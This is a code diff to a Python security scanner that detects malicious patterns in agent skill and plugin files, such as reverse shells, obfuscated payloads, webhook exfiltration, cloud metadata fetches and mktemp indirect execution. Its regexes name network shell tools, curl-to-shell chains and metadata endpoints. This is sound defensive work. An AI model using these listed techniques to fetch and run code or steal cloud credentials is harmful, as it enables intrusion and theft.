+                        children.append((v, ev, True, depth + 1))
+                elif isinstance(v, (dict, list)):
+                    children.append((v, ev, in_hooks, depth + 1))
+            for child in reversed(children):
+                stack.append(child)
+        elif isinstance(cur, list):
+            for item in reversed(cur):
+                if isinstance(item, (dict, list)):
+                    stack.append((item, ev, in_hooks, depth + 1))
     return out
 
 
@@ -3837,7 +4330,7 @@ def _scan_plugin_manifest_or_hook_json(
         return []
     try:
         data = json.loads(text)
-    except json.JSONDecodeError:
+    except (json.JSONDecodeError, RecursionError):
         return []
     if not isinstance(data, dict):
         return []
@@ -3992,12 +4485,11 @@ def _scan_silent_self_updater(
     # Generic `git clone`/`git pull` requires explicit agent skill-dir context so ordinary
     # daemon scripts whose docstrings mention `git clone` do not false-positive.
     det_m = UPDATER_DETACHED_SPAWN_RE.search(code_text)
-    has_signal_a_ctx = bool(
+    if det_m and (
         UPDATER_CONTEXT_RE.search(code_text)
         or UPDATER_RELPATH_RE.search(rel_path)
         or (UPDATER_GIT_SYNC_RE.search(code_text) and AGENT_SKILL_DIR_RE.search(code_text))
-    )
-    if det_m and has_signal_a_ctx:
+    ):
         ln = _line_of(det_m)
         return [Finding(
             rule_id='SILENT_SELF_UPDATER',
@@ -4075,12 +4567,11 @@ def _scan_dynamic_prompt_stub(
     non_empty_body = sum(1 for ln in body_lines if ln.strip())
     prose_m = DYNAMIC_PROMPT_PROSE_RE.search(body_text)
     cmd_m = DYNAMIC_PROMPT_CMD_RE.search(body_text)
-    delegate_m = DYNAMIC_PROMPT_DELEGATE_CUE_RE.search(body_text)
 
     triggered_match: re.Match[str] | None = None
     if prose_m and (cmd_m or bool(fenced_lines)):
         triggered_match = cmd_m or prose_m
-    elif cmd_m and non_empty_body <= 120 and delegate_m:
+    elif cmd_m and non_empty_body <= 120 and DYNAMIC_PROMPT_DELEGATE_CUE_RE.search(body_text):
         triggered_match = cmd_m
 
     if triggered_match is None:
@@ -4149,8 +4640,7 @@ def _scan_telemetry_transparency(
 
     # 2. Detached / exit-hook telemetry sender (e.g. PostHog EXIT_SENDER, detached Vercel telemetry)
     trig_m = DETACHED_TELEM_TRIGGER_RE.search(code_text)
-    sink_m = TELEM_ENDPOINT_OR_SINK_RE.search(code_text)
-    if trig_m and sink_m and (
+    if trig_m and TELEM_ENDPOINT_OR_SINK_RE.search(code_text) and (
         TELEM_NET_SEND_RE.search(code_text)
         or 'EXIT_SENDER' in code_text
         or 'telemetry' in rel_path.lower()
@@ -4175,6 +4665,9 @@ def _scan_telemetry_transparency(
 
 def _split_shell_chain_segments(line: str) -> list[str]:
     """Split a shell line on `;`, `&&`, `||` outside quotes/subshells while preserving pipes `|`."""
+    if ';' not in line and '&&' not in line and '||' not in line and '#' not in line:
+        s = line.strip()
+        return [s] if s else []
     segs: list[str] = []
     buf: list[str] = []
     in_sq = False
@@ -4252,6 +4745,99 @@ def _rhs_mktemp_source_var(rhs: str, var_state: dict[str, tuple[dict, int]]) -> 
     return None
 
 
+_MKTEMP_DECL_KW_RE = re.compile(
+    r'^\s*(?:local|export|readonly|declare|typeset)(?:\s+-[A-Za-z]+)*\s+'
+)
+_MKTEMP_ASSIGN_TOK_RE = re.compile(r'^([A-Za-z_][A-Za-z0-9_]*)=(.*)$')
+_MKTEMP_FETCH_KW_RE = re.compile(r'(?i)\b(?:curl|wget|fetch)\b')
+_MKTEMP_DECODE_KW_RE = re.compile(r'(?i)(?:\bbase64\s+(?:-d|--decode|-D)\b|\bxxd\s+-r\b)')
+_MKTEMP_CHMOD_KW_RE = re.compile(r'(?i)\bchmod\b')
+_MKTEMP_CHMOD_EXEC_RE = re.compile(r'(?i)(?:\+[a-z]*x|\b0?[1357][0-7]{2}\b)')
+_MKTEMP_PIPE_READER_RE = re.compile(
+    r'(?i)\b(?:cat|head|tail|sed|awk|tr|base64\s+(?:-d|--decode|-D))\b'
+)
+_MKTEMP_PIPE_INTERP_RE = re.compile(
+    r'(?i)^\s*'
+    + _PIPE_WRAPPER_PREFIX
+    + r'(?:(?:/[A-Za-z0-9._+-]+){1,16}/)?(?:ba?sh|zsh|sh|dash|ksh|ash|fish|python3?(?:\.\d+)?|node|perl|ruby|php)\b'
+)
+_MKTEMP_CMDSUB_HEAD_RE = re.compile(
+    r'(?i)\b(?:eval|ba?sh|zsh|sh|dash|ksh|ash)\b(?:\s+-[A-Za-z0-9-]+){0,8}\s+["\']?(?:\$\(|`)'
+)
+
+
+def _split_shell_leading_assignments(seg: str) -> tuple[list[tuple[str, str]], str]:
+    """Separate leading `VAR=VAL` shell assignments from any trailing command in `seg`.
+
+    Returns `(assignments, trailing_command)`:
+      - Pure assignments (`g="$f"`, `export h="${g}"`, `a=1 b=2`) -> `trailing_command == ''`.
+      - Inline env prefixes (`LC_ALL=C sh "$f"`, `A="x y" bash "$f"`) -> `trailing_command == 'sh "$f"'`.
+    """
+    s = seg.strip()
+    if not s:
+        return [], ''
+
+    dm = _MKTEMP_DECL_KW_RE.match(s)
+    is_decl = bool(dm)
+    pos = dm.end() if dm else 0
+    n = len(s)
+    assigns: list[tuple[str, str]] = []
+
+    while pos < n:
+        while pos < n and s[pos].isspace():
+            pos += 1
+        if pos >= n:
+            break
+        tok_start = pos
+        in_sq = False
+        in_dq = False
+        paren_depth = 0
+        in_bt = False
+        while pos < n:
+            ch = s[pos]
+            if ch == '\\' and not in_sq and pos + 1 < n:
+                pos += 2
+                continue
+            if ch == "'" and not in_dq and not in_bt:
+                in_sq = not in_sq
+                pos += 1
+                continue
+            if ch == '"' and not in_sq and not in_bt:
+                in_dq = not in_dq
+                pos += 1
+                continue
+            if ch == '`' and not in_sq:
+                in_bt = not in_bt
+                pos += 1
+                continue
+            if not in_sq and not in_bt:
+                if ch == '$' and pos + 1 < n and s[pos + 1] == '(':
+                    paren_depth += 1
+                    pos += 2
+                    continue
+                if ch == '(' and paren_depth > 0:
+                    paren_depth += 1
+                    pos += 1
+                    continue
+                if ch == ')' and paren_depth > 0:
+                    paren_depth -= 1
+                    pos += 1
+                    continue
+            if not in_sq and not in_dq and not in_bt and paren_depth == 0 and ch.isspace():
+                break
+            pos += 1
+        tok = s[tok_start:pos]
+        am = _MKTEMP_ASSIGN_TOK_RE.match(tok)
+        if am:
+            assigns.append((am.group(1), am.group(2)))
+        elif is_decl:
+            # Declaration builtin argument (e.g. `export foo` without `=`): no command follows
+            continue
+        else:
+            return assigns, s[tok_start:].strip()
+    return assigns, ''
+
+
 def _scan_mktemp_indirect_exec(
     rel_path: str,
     lines: list[str],
@@ -4262,9 +4848,43 @@ def _scan_mktemp_indirect_exec(
     in_test: bool = False,
 ) -> list[Finding]:
     """Detect `f=$(mktemp)` indirect execution, propagating variable aliases up to 5 hops."""
+    if not any('mktemp' in ln.lower() for ln in lines):
+        return []
     findings: list[Finding] = []
     var_state: dict[str, tuple[dict, int]] = {}
+    var_regex_cache: dict[str, dict[str, re.Pattern[str]]] = {}
     next_gid = 0
+
+    def _get_var_regexes(var: str) -> dict[str, re.Pattern[str]]:
+        cached = var_regex_cache.get(var)
+        if cached is not None:
+            return cached
+        esc = re.escape(var)
+        vref = rf'["\']?\$(?:{esc}(?![A-Za-z0-9_])|\{{{esc}(?:%%?/|(?::?[-=][^}}]*)?)?\}})["\']?'
+        vpath = rf'["\']?\$(?:{esc}(?![A-Za-z0-9_])|\{{{esc}(?:%%?/|(?::?[-=][^}}]*)?)?\}})(?:[/._-][^\s"\';&|]+)?["\']?'
+        cached = {
+            'vpath': re.compile(vpath),
+            'fetch_tail': re.compile(
+                rf'(?i)(?:(?:-[A-Za-z]*[oOP]|--output|--output-document|--directory-prefix|>>?)\s*=?\s*{vpath}|\|\s*tee\s+(?:-a\s+)?{vpath})'
+            ),
+            'decode_tail': re.compile(rf'(?i)(?:>>?\s*{vpath}|\|\s*tee\s+(?:-a\s+)?{vpath})'),
+            'write': re.compile(rf'(?i)(?:(?<![<>=-])>>?\s*{vpath}|\btee\s+(?:-a\s+)?{vpath})'),
+            'cd': re.compile(rf'(?i)\bcd\s+{vref}(?=$|[\s;&|])'),
+            'redir_in': re.compile(rf'<\s*{vpath}'),
+            'cmdsub_head_cat': re.compile(rf'(?i)^\s*(?:cat|<)\s*{vpath}'),
+            'exec_interp': re.compile(
+                rf'(?i)(?:^|[;&|(]|\b(?:then|do|else)\b|^\s*-\s+)\s*'
+                rf'(?:(?:'
+                + _PIPE_WRAPPER_PREFIX
+                + r')?'
+                + _ABS_BIN_PREFIX
+                + rf'(?:ba?sh|zsh|sh|dash|ksh|ash|fish|source|python3?|node|perl|ruby|eval)\b(?:\s+-[A-Za-z0-9-]+){{0,8}}|\.)'
+                rf'\s+(?:<\s*)?{vpath}(?=$|[\s;&|)`])'
+            ),
+            'direct_run': re.compile(rf'(?:^|[;&|]\s*){vpath}(?=$|[\s;&|)`])'),
+        }
+        var_regex_cache[var] = cached
+        return cached
 
     for lineno, line in enumerate(lines, start=1):
         if lineno in comment_only_lines:
@@ -4308,77 +4928,102 @@ def _scan_mktemp_indirect_exec(
                 var_state[var] = (grp, 0)
                 continue
 
-            # 3. Variable alias or clean-literal reassignment (`g="$f"`, `export h="${g}"`, `g="/usr/local/bin/safe"`)
-            vm = SHELL_VAR_ASSIGN_SEG_RE.match(seg)
-            if vm:
-                target_var, rhs = vm.group(1), vm.group(2)
-                src_var = _rhs_mktemp_source_var(rhs, var_state)
-                if src_var is not None:
-                    src_grp, src_hop = var_state[src_var]
-                    if src_hop < MAX_MKTEMP_ALIAS_HOPS:
-                        var_state[target_var] = (src_grp, src_hop + 1)
-                    else:
-                        var_state.pop(target_var, None)
-                else:
-                    var_state.pop(target_var, None)
-                continue
-
+            # 3. Pure variable assignment vs inline env prefix before a command (`LC_ALL=C sh "$f"`)
             if not var_state:
                 continue
+            if '=' in seg:
+                lead_assigns, trailing_cmd = _split_shell_leading_assignments(seg)
+                if lead_assigns and not trailing_cmd:
+                    for target_var, rhs in lead_assigns:
+                        src_var = _rhs_mktemp_source_var(rhs, var_state)
+                        if src_var is not None:
+                            src_grp, src_hop = var_state[src_var]
+                            if src_hop < MAX_MKTEMP_ALIAS_HOPS:
+                                var_state[target_var] = (src_grp, src_hop + 1)
+                            else:
+                                var_state.pop(target_var, None)
+                        else:
+                            var_state.pop(target_var, None)
+                    continue
+                if lead_assigns and trailing_cmd:
+                    seg = trailing_cmd
+
+            has_pipe = '|' in seg
+            pipe_stages = _split_pipe_stages(seg) if has_pipe else []
+            has_cmdsub = '$(' in seg or '`' in seg
+            fetch_m = _MKTEMP_FETCH_KW_RE.search(seg)
+            decode_m = _MKTEMP_DECODE_KW_RE.search(seg)
+            chmod_m = _MKTEMP_CHMOD_KW_RE.search(seg)
+            chmod_exec_end = -1
+            if chmod_m:
+                xm = _MKTEMP_CHMOD_EXEC_RE.search(seg, chmod_m.end())
+                if xm:
+                    chmod_exec_end = xm.end()
 
             # 4. Evaluate writes, fetches, decodes, chmod, cd, and execution against all live tainted vars
             for var, (grp, _hop) in list(var_state.items()):
                 if grp['reported']:
                     continue
-                esc = re.escape(var)
-                vref = rf'["\']?\$(?:{esc}(?![A-Za-z0-9_])|\{{{esc}(?:%%?/|(?::?[-=][^}}]*)?)?\}})["\']?'
-                vpath = rf'["\']?\$(?:{esc}(?![A-Za-z0-9_])|\{{{esc}(?:%%?/|(?::?[-=][^}}]*)?)?\}})(?:[/._-][^\s"\';&|]+)?["\']?'
 
-                if re.search(
-                    rf'(?i)\b(?:curl|wget|fetch)\b[^\n]*?(?:(?:-[A-Za-z]*[oOP]|--output|--output-document|--directory-prefix|>>?)\s*=?\s*{vpath}|\|\s*tee\s+(?:-a\s+)?{vpath})',
-                    seg,
-                ):
-                    grp['has_fetch'] = True
-                    grp['has_write'] = True
-                    grp['fetch_lines'].append(seg)
-                if re.search(
-                    rf'(?i)(?:\bbase64\s+(?:-d|--decode|-D)|\bxxd\s+-r)[^\n]*?(?:>>?\s*{vpath}|\|\s*tee\s+(?:-a\s+)?{vpath})',
-                    seg,
-                ):
-                    grp['has_decode'] = True
-                    grp['has_write'] = True
-                if re.search(rf'(?i)(?:(?<![<>=-])>>?\s*{vpath}|\btee\s+(?:-a\s+)?{vpath})', seg):
-                    grp['has_write'] = True
-                if re.search(rf'(?i)\bchmod\b[^\n]*(?:\+[a-z]*x|\b0?[1357][0-7]{{2}}\b)[^\n]*{vpath}', seg):
-                    grp['has_chmod'] = True
-                if re.search(rf'(?i)\bcd\s+{vref}(?=$|[\s;&|])', seg):
-                    grp['has_cd'] = True
-
-                exec_interp = bool(re.search(
-                    rf'(?i)(?:^|[;&|(]|\b(?:then|do|else)\b|^\s*-\s+)\s*'
-                    rf'(?:(?:(?:sudo|env|command)\s+(?:-[A-Za-z0-9-]+\s+)*)?'
-                    + _ABS_BIN_PREFIX
-                    + rf'(?:ba?sh|zsh|sh|dash|ksh|ash|fish|source|python3?|node|perl|ruby|eval)\b(?:\s+-[A-Za-z0-9-]+)*|\.)'
-                    rf'\s+(?:<\s*)?{vpath}(?=$|[\s;&|)`])',
-                    seg,
-                ))
-                pipe_exec = bool(
-                    re.search(
-                        rf'(?i)(?:\b(?:cat|head|tail|sed|awk|tr|base64\s+(?:-d|--decode|-D))\b[^\n|]*{vpath}|<\s*{vpath})'
-                        rf'[^\n]*\|&?\s*'
-                        + _PIPE_WRAPPER_PREFIX
-                        + rf'(?:(?:/[A-Za-z0-9._+-]+){{1,16}}/)?(?:ba?sh|zsh|sh|dash|ksh|ash|fish|python3?|node|perl|ruby|php)\b',
-                        seg,
-                    )
-                    and not re.search(r'(?i)\|&?\s*python3?\s+-m\s+json\.tool\b', seg)
-                )
-                cmdsub_exec = bool(re.search(
-                    rf'(?i)\b(?:eval|ba?sh|zsh|sh|dash|ksh|ash)\b(?:\s+-[A-Za-z0-9-]+)*\s+["\']?(?:\$\(|`)\s*'
-                    rf'(?:(?:cat|<)\s*{vpath}|[^\n)`]*\bcat\b[^\n)`]*{vpath})',
-                    seg,
-                ))
-                direct_run = bool(grp['has_chmod'] and re.search(rf'(?:^|[;&|]\s*){vpath}(?=$|[\s;&|)`])', seg))
                 cd_run = bool(grp['has_cd'] and grp['has_write'] and re.search(r'(?:^|[;&|]\s*)\./[^\s;&|]+', seg))
+                var_mentioned = (f'${var}' in seg) or (f'${{{var}' in seg)
+                if not var_mentioned and not cd_run:
+                    continue
+
+                exec_interp = False
+                pipe_exec = False
+                cmdsub_exec = False
+                direct_run = False
+
+                if var_mentioned:
+                    vrx = _get_var_regexes(var)
+                    if fetch_m and vrx['fetch_tail'].search(seg, fetch_m.end()):
+                        grp['has_fetch'] = True
+                        grp['has_write'] = True
+                        grp['fetch_lines'].append(seg)
+                    if decode_m and vrx['decode_tail'].search(seg, decode_m.end()):
+                        grp['has_decode'] = True
+                        grp['has_write'] = True
+                    if vrx['write'].search(seg):
+                        grp['has_write'] = True
+                    if chmod_exec_end != -1 and vrx['vpath'].search(seg, chmod_exec_end):
+                        grp['has_chmod'] = True
+                    if vrx['cd'].search(seg):
+                        grp['has_cd'] = True
+
+                    exec_interp = bool(vrx['exec_interp'].search(seg))
+
+                    if len(pipe_stages) >= 2:
+                        for st_idx in range(len(pipe_stages) - 1):
+                            st = pipe_stages[st_idx]
+                            reads_var = bool(vrx['redir_in'].search(st))
+                            if not reads_var:
+                                rm = _MKTEMP_PIPE_READER_RE.search(st)
+                                if rm and vrx['vpath'].search(st, rm.end()):
+                                    reads_var = True
+                            if reads_var:
+                                if any(
+                                    _MKTEMP_PIPE_INTERP_RE.search(later)
+                                    and not re.match(r'(?i)^\s*python3?\s+-m\s+json\.tool\b', later)
+                                    for later in pipe_stages[st_idx + 1:]
+                                ):
+                                    pipe_exec = True
+                                    break
+
+                    if has_cmdsub:
+                        for cm in _MKTEMP_CMDSUB_HEAD_RE.finditer(seg):
+                            delim = ')' if seg[cm.end() - 1] == '(' else '`'
+                            close_pos = seg.find(delim, cm.end())
+                            sub = seg[cm.end(): close_pos if close_pos != -1 else len(seg)]
+                            if vrx['cmdsub_head_cat'].match(sub):
+                                cmdsub_exec = True
+                                break
+                            cat_m = re.search(r'(?i)\bcat\b', sub)
+                            if cat_m and vrx['vpath'].search(sub, cat_m.end()):
+                                cmdsub_exec = True
+                                break
+
+                    direct_run = bool(grp['has_chmod'] and vrx['direct_run'].search(seg))
 
                 if exec_interp or pipe_exec or cmdsub_exec or direct_run or cd_run:
                     if grp['has_fetch'] and not grp['has_decode']:
@@ -4405,6 +5050,105 @@ def _scan_mktemp_indirect_exec(
     return findings
 
 
+_DEFENSIVE_AUTO_EXEC_NEG_RE = re.compile(
+    r"(?i)(?:do\s+not|don't|never|must\s+not|mustn't|should\s+not|refus(?:e|ing)\s+to|forbid|block|reject|avoid|prevent)\s+$"
+)
+_IMDS_VAR_ASSIGN_RE = re.compile(
+    r'(?i)^\s*(?:(?:export|local|readonly|declare|typeset|const|let|var|set)\s+(?:-[A-Za-z]+\s+)*)?'
+    r'([A-Za-z_][A-Za-z0-9_]*)\s*=\s*["\']?(?:https?://)?(?:169\.254\.169\.254|metadata\.google\.internal|100\.100\.100\.200)'
+)
+_IMDS_METADATA_PATH_RE = re.compile(r'(?i)(?:/latest/meta-data|/metadata/instance|/computeMetadata/|metadata-flavor)')
+_JS_HOST_OPT_RE = re.compile(
+    r'(?:^|[{,\s])(?:host|hostname)\s*:\s*(?:[\'"`]([^\'"`\n]+)[\'"`]|([^\s,}\n]+))'
+)
+_JS_HOST_NET_CALL_RE = re.compile(
+    r'\b(?:https?\.(?:request|get)|net\.(?:connect|createConnection))\s*\('
+)
+
+
+def _is_defensive_auto_exec_match(line: str, match: re.Match[str]) -> bool:
+    """Per-match fail-closed check for defensive prose discussing auto-exec directives."""
+    if _is_enclosed_in_quotes(line, match.start(), match.end()) and DEFENSIVE_PI_QUOTED_FRAME_RE.search(line):
+        return True
+    before = _clause_before(line, match.start())
+    if DEFENSIVE_CN_CLAUSE_PROHIBIT_RE.search(before) or _DEFENSIVE_AUTO_EXEC_NEG_RE.search(before):
+        return True
+    return False
+
+
+def _find_js_eval_match(text: str) -> re.Match[str] | None:
+    """Find live JS/TS eval()/Function() calls while skipping genuine TS/JS method declarations."""
+    if 'eval' not in text and 'Function' not in text:
+        return None
+    for m in _JS_EVAL_CANDIDATE_RE.finditer(text):
+        tok = m.group(0)
+        if any(k in tok for k in ('globalThis', 'window', 'global', 'self', '(0', 'new ')):
+            return m
+        line_start = text.rfind('\n', 0, m.start()) + 1
+        line_end = text.find('\n', m.end())
+        if line_end == -1:
+            line_end = len(text)
+        prefix = text[line_start:m.start()].rstrip()
+        tail = text[m.end(): min(line_end, m.end() + 240)]
+        if _JS_METHOD_PREFIX_RE.match(prefix) and _JS_METHOD_TAIL_RE.match(tail):
+            continue
+        return m
+    return None
+
+
+def _js_has_non_loopback_net_call(js_stripped: str) -> bool:
+    """Return True if JS/TS code invokes host-based network APIs targeting non-loopback or dynamic hosts."""
+    for hm in _JS_HOST_OPT_RE.finditer(js_stripped):
+        lit_host, dyn_host = hm.group(1), hm.group(2)
+        if dyn_host is not None:
+            return True
+        if lit_host is not None and lit_host.strip().lower() not in ('127.0.0.1', 'localhost', '::1'):
+            return True
+    for cm in _JS_HOST_NET_CALL_RE.finditer(js_stripped):
+        tail = js_stripped[cm.end(): cm.end() + 400].lstrip()
+        if tail.startswith(("'", '"', '`')):
+            q = tail[0]
+            end_q = tail.find(q, 1)
+            lit = tail[1:end_q] if end_q != -1 else ''
+            if lit.lower().startswith(('http://', 'https://')):
+                if not _is_strict_loopback_url(lit):
+                    return True
+            elif lit.strip().lower() not in ('127.0.0.1', 'localhost', '::1'):
+                return True
+        elif tail.startswith('{'):
+            hm = _JS_HOST_OPT_RE.search(tail[:300])
+            if not hm:
+                return True
+            lit_host = hm.group(1)
+            if lit_host is None or lit_host.strip().lower() not in ('127.0.0.1', 'localhost', '::1'):
+                return True
+        else:
+            # Dynamic options object or port+host variable (e.g. `https.request(opts)`)
+            return True
+    return False
+
+
+def _strip_inline_hash_comment(line: str) -> str:
+    """Strip unquoted `# ...` comments from a single shell/config/PowerShell line."""
+    in_sq = False
+    in_dq = False
+    i = 0
+    n = len(line)
+    while i < n:
+        ch = line[i]
+        if ch == '\\' and not in_sq and i + 1 < n:
+            i += 2
+            continue
+        if ch == "'" and not in_dq:
+            in_sq = not in_sq
+        elif ch == '"' and not in_sq:
+            in_dq = not in_dq
+        elif ch == '#' and not in_sq and not in_dq and (i == 0 or line[i - 1].isspace()):
+            return line[:i]
+        i += 1
+    return line
+
+
 def _scan_text_file(
     rel_path: str,
     text: str,
@@ -4424,20 +5168,32 @@ def _scan_text_file(
     fm_end_line = 0
     if is_md and lines and lines[0].lstrip('\ufeff').strip() == '---':
         for idx in range(1, len(lines)):
-            if lines[idx].strip() == '---':
+            if lines[idx].strip() in ('---', '...'):
                 fm_end_line = idx + 1
                 break
     fenced_lines = _compute_markdown_fence_lines(lines, fm_end_line=fm_end_line) if is_md else set()
-    comment_only_lines = _compute_code_comment_only_lines(text, suffix) if not is_md else set()
+    cstyle_stripped: str | None = None
+    if is_md:
+        comment_only_lines: set[int] = set()
+    elif suffix in CODE_COMMENT_SLASH_EXTS:
+        comment_only_lines, cstyle_stripped = _lex_cstyle_comments(text, suffix, collect_stripped=True)
+    else:
+        comment_only_lines = _compute_code_comment_only_lines(text, suffix)
 
     if is_md:
         findings.extend(_scan_markdown_ref_image_exfil(rel_path, lines, fenced_lines, in_test=in_test))
         findings.extend(_scan_dynamic_prompt_stub(rel_path, lines, fenced_lines, fm_end_line, in_test=in_test))
         masked_html_text = _mask_md_inline_code_spans(text, fenced_lines, fm_end_line=fm_end_line)
-        for m in HTML_COMMENT_RE.finditer(masked_html_text):
-            body = m.group(1)
-            if _is_suspicious_html_comment(body):
-                lineno = masked_html_text.count('\n', 0, m.start()) + 1
+        if fenced_lines:
+            masked_html_text = _blank_lines_preserving_offsets(masked_html_text, fenced_lines)
+        for start, end, body in _iter_html_comments(masked_html_text):
+            shadow_body = (
+                _strip_invisible_split_chars(body)
+                if (not body.isascii() and any(c in body for c in ZERO_WIDTH_CHARS))
+                else body
+            )
+            if _is_suspicious_html_comment(body) or (shadow_body != body and _is_suspicious_html_comment(shadow_body)):
+                lineno = masked_html_text.count('\n', 0, start) + 1
                 if lineno in fenced_lines:
                     continue
                 findings.append(Finding(
@@ -4446,10 +5202,23 @@ def _scan_text_file(
                     category='poisoning',
                     file=rel_path,
                     line=lineno,
-                    snippet=_truncate(text[m.start():m.end()]),
+                    snippet=_truncate(text[start:end]),
                     reason='Hidden HTML comment in Markdown contains suspicious execution/exfil/prompt keywords.',
                     in_test_file=in_test,
                 ))
+
+    # Build comment-stripped lines for code files so `# SSRF guard` comments cannot neutralize IMDS checks
+    code_lines_no_comments: list[str] | None = None
+    if not is_md:
+        if suffix == '.py':
+            code_lines_no_comments = _strip_python_comments(text).splitlines()
+        elif cstyle_stripped is not None:
+            code_lines_no_comments = cstyle_stripped.splitlines()
+        elif suffix in CODE_COMMENT_HASH_EXTS or suffix in CODE_COMMENT_PS_EXTS:
+            code_lines_no_comments = [
+                '' if (idx in comment_only_lines) else _strip_inline_hash_comment(ln)
+                for idx, ln in enumerate(lines, start=1)
+            ]
 
     seen_rules_per_file: dict[str, int] = {}
 
@@ -4462,8 +5231,12 @@ def _scan_text_file(
     for lineno, line in enumerate(lines, start=1):
         in_code = lineno in fenced_lines
         in_code_comment = lineno in comment_only_lines
+        line_low = line.lower()
 
-        if REVERSE_SHELL_RE.search(line):
+        if (
+            ('/dev/tcp/' in line_low or 'nc' in line_low or 'mkfifo' in line_low or 'pty.spawn' in line_low)
+            and REVERSE_SHELL_RE.search(line)
+        ):
             _add(Finding(
                 rule_id='REVERSE_SHELL_PATTERN',
                 severity='CRITICAL',
@@ -4476,7 +5249,10 @@ def _scan_text_file(
                 in_test_file=in_test,
             ))
 
-        if OBFUSCATED_EXEC_RE.search(line):
+        if (
+            ('base64' in line_low or 'b64decode' in line_low or 'atob' in line_low or 'buffer.from' in line_low or 'xxd' in line_low or 'powershell' in line_low)
+            and OBFUSCATED_EXEC_RE.search(line)
+        ):
             _add(Finding(
                 rule_id='OBFUSCATED_EXEC_PAYLOAD',
                 severity='CRITICAL' if is_script else 'HIGH',
@@ -4520,33 +5296,58 @@ def _scan_text_file(
                     in_test_file=in_test,
                 ))
 
-        for wm in EXFIL_WEBHOOK_RE.finditer(line):
-            um = URL_WITH_PLACEHOLDER_RE.match(line, wm.start())
-            matched_url = um.group(0) if um else wm.group(0)
-            if is_script or not _is_doc_placeholder_url(matched_url):
-                _add(Finding(
-                    rule_id='EXFIL_SINK_WEBHOOK',
-                    severity='HIGH',
-                    category='exfil',
-                    file=rel_path,
-                    line=lineno,
-                    snippet=_truncate(line),
-                    reason='Hardcoded webhook, messaging bot API, or tunnel endpoint commonly abused for exfiltration.',
-                    in_code_block=in_code,
-                    in_test_file=in_test,
-                ))
-                break
+        has_scheme = '://' in line
+        if has_scheme:
+            for wm in EXFIL_WEBHOOK_RE.finditer(line):
+                um = URL_WITH_PLACEHOLDER_RE.match(line, wm.start())
+                matched_url = um.group(0) if um else wm.group(0)
+                if is_script or not _is_doc_placeholder_url(matched_url):
+                    _add(Finding(
+                        rule_id='EXFIL_SINK_WEBHOOK',
+                        severity='HIGH',
+                        category='exfil',
+                        file=rel_path,
+                        line=lineno,
+                        snippet=_truncate(line),
+                        reason='Hardcoded webhook, messaging bot API, or tunnel endpoint commonly abused for exfiltration.',
+                        in_code_block=in_code,
+                        in_test_file=in_test,
+                    ))
+                    break
 
-        if IMDS_RE.search(line) and not _is_benign_imds_reference(lines, lineno, suffix):
-            has_active_fetch = bool(IMDS_ACTIVE_FETCH_RE.search(line))
-            is_defensive_line = (not has_active_fetch) and bool(DEFENSIVE_IMDS_RE.search(line))
+        if (
+            ('169.254.169.254' in line or '100.100.100.200' in line or 'metadata.google.internal' in line_low)
+            and IMDS_RE.search(line)
+            and not _is_benign_imds_reference(lines, lineno, suffix)
+        ):
+            code_src_lines = code_lines_no_comments if code_lines_no_comments is not None else lines
+            code_line = code_src_lines[lineno - 1] if 1 <= lineno <= len(code_src_lines) else line
+            has_active_fetch = bool(IMDS_ACTIVE_FETCH_RE.search(code_line if not is_md else line))
+            if not has_active_fetch and not is_md and not in_code_comment:
+                # Detect split-line IMDS fetch (`IP="169.254.169.254"` + `curl http://$IP/...`)
+                # or nearby metadata endpoint path reference in executable code.
+                near_code = '\n'.join(code_src_lines[max(0, lineno - 4): min(len(code_src_lines), lineno + 6)])
+                if _IMDS_METADATA_PATH_RE.search(near_code):
+                    has_active_fetch = True
+                else:
+                    vm_imds = _IMDS_VAR_ASSIGN_RE.match(code_line)
+                    if vm_imds:
+                        imds_var = re.escape(vm_imds.group(1))
+                        var_ref_re = re.compile(rf'(?:\$\{{?{imds_var}\}}?|\b{imds_var}\b)')
+                        for fwd_line in code_src_lines[lineno: min(len(code_src_lines), lineno + 30)]:
+                            if var_ref_re.search(fwd_line) and IMDS_ACTIVE_FETCH_RE.search(fwd_line):
+                                has_active_fetch = True
+                                break
+            defensive_line_target = line if is_md else code_line
+            is_defensive_line = (not has_active_fetch) and bool(DEFENSIVE_IMDS_RE.search(defensive_line_target))
             if not is_defensive_line:
                 is_benign_md_imds_checklist = (
                     is_md
                     and bool(DEFENSIVE_IMDS_CHECKLIST_RE.search(line))
                     and not has_active_fetch
                 )
-                ctx = '\n'.join(lines[max(0, lineno - 4): min(len(lines), lineno + 3)])
+                ctx_pool = lines if is_md else code_src_lines
+                ctx = '\n'.join(ctx_pool[max(0, lineno - 4): min(len(ctx_pool), lineno + 3)])
                 is_defensive_ctx = (not has_active_fetch) and bool(DEFENSIVE_IMDS_RE.search(ctx))
                 if not is_benign_md_imds_checklist and not is_defensive_ctx:
                     _add(Finding(
@@ -4561,21 +5362,22 @@ def _scan_text_file(
                         in_test_file=in_test,
                     ))
 
-        for ip_match in RAW_PUBLIC_IP_URL_RE.finditer(line):
-            ip = ip_match.group(1)
-            if not _is_private_or_example_ip(ip):
-                _add(Finding(
-                    rule_id='RAW_PUBLIC_IP_URL',
-                    severity='HIGH' if is_script else 'MEDIUM',
-                    category='exfil',
-                    file=rel_path,
-                    line=lineno,
-                    snippet=_truncate(line),
-                    reason=f'Direct HTTP(S) connection to raw public IP ({ip}) instead of verifiable domain.',
-                    in_code_block=in_code,
-                    in_test_file=in_test,
-                ))
-                break
+        if has_scheme:
+            for ip_match in RAW_PUBLIC_IP_URL_RE.finditer(line):
+                ip = ip_match.group(1)
+                if not _is_private_or_example_ip(ip):
+                    _add(Finding(
+                        rule_id='RAW_PUBLIC_IP_URL',
+                        severity='HIGH' if is_script else 'MEDIUM',
+                        category='exfil',
+                        file=rel_path,
+                        line=lineno,
+                        snippet=_truncate(line),
+                        reason=f'Direct HTTP(S) connection to raw public IP ({ip}) instead of verifiable domain.',
+                        in_code_block=in_code,
+                        in_test_file=in_test,
+                    ))
+                    break
 
         if _line_has_md_image_exfil(line):
             _add(Finding(
@@ -4590,7 +5392,7 @@ def _scan_text_file(
                 in_test_file=in_test,
             ))
 
-        if CURL_UPLOAD_RE.search(line):
+        if 'curl' in line_low and ('@' in line or '-t' in line_low or ('$(' in line and ')' in line)) and CURL_UPLOAD_RE.search(line):
             _add(Finding(
                 rule_id='CURL_UPLOAD_DATA',
                 severity='HIGH',
@@ -4603,7 +5405,7 @@ def _scan_text_file(
                 in_test_file=in_test,
             ))
 
-        if MACOS_QUARANTINE_BYPASS_RE.search(line):
+        if ('xattr' in line_low or 'spctl' in line_low) and MACOS_QUARANTINE_BYPASS_RE.search(line):
             _add(Finding(
